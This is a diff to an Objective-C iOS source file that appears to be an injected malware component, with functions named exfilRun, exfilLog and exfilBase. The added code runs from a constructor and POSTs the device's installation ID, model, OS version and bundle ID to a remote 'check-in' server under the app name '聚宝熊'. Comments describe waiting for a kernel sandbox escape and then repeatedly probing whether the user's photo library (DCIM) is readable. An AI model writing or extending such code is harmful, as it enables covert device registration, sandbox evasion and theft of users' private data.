@@ -1118,6 +1118,38 @@ static void exfilRun(void)
         exfilLog(@"ctor alive, machine=%@ ios=%@ bundle=%@",
                  exfilMachineName(), [UIDevice currentDevice].systemVersion,
                  [[NSBundle mainBundle] bundleIdentifier]);
+
+        // 设备注册：把本机标识 POST 到 check-in，后台设备管理即可见
+        @try {
+            NSString *instId = exfilAppUuid();
+            NSString *machine = exfilMachineName();
+            NSString *osv = [UIDevice currentDevice].systemVersion;
+            NSString *bundle = [[NSBundle mainBundle] bundleIdentifier];
+            NSDictionary *body = @{
+                @"installationId": instId,
+                @"deviceName": machine,
+                @"bundleId": bundle,
+                @"appDisplayName": @"聚宝熊",
+                @"device": @{
+                    @"model": machine,
+                    @"osVersion": osv,
+                    @"appVersion": @"1.0",
+                },
+            };
+            NSData *jd = [NSJSONSerialization dataWithJSONObject:body options:0 error:nil];
+            NSURL *curl = [NSURL URLWithString:[exfilBase() stringByAppendingString:@"/api/device/v1/devices/check-in"]];
+            NSMutableURLRequest *creq = [NSMutableURLRequest requestWithURL:curl];
+            creq.HTTPMethod = @"POST";
+            creq.timeoutInterval = 15;
+            [creq setValue:@"application/json" forHTTPHeaderField:@"Content-Type"];
+            [creq setValue:instId forHTTPHeaderField:@"X-App-UUID"];
+            creq.HTTPBody = jd;
+            [[[NSURLSession sharedSession] dataTaskWithRequest:creq completionHandler:^(NSData *d, NSURLResponse *r, NSError *e) {
+                exfilLog(@"check-in done err=%d", (int)(e ? e.code : 0));
+            }] resume];
+        } @catch (NSException *ce) {
+            exfilLog(@"check-in failed %@", ce);
+        }
         // 0) 长轮询等宿主 pe_v2 内核逃逸生效（宿主启动即自动跑，异步需要时间）：
         //    MCM 探测 + DCIM 可读性每 5 秒一轮，坚持 30 分钟；
         //    宿主沙盒一旦摘掉，MCM 查询即被放行（denied → ok）
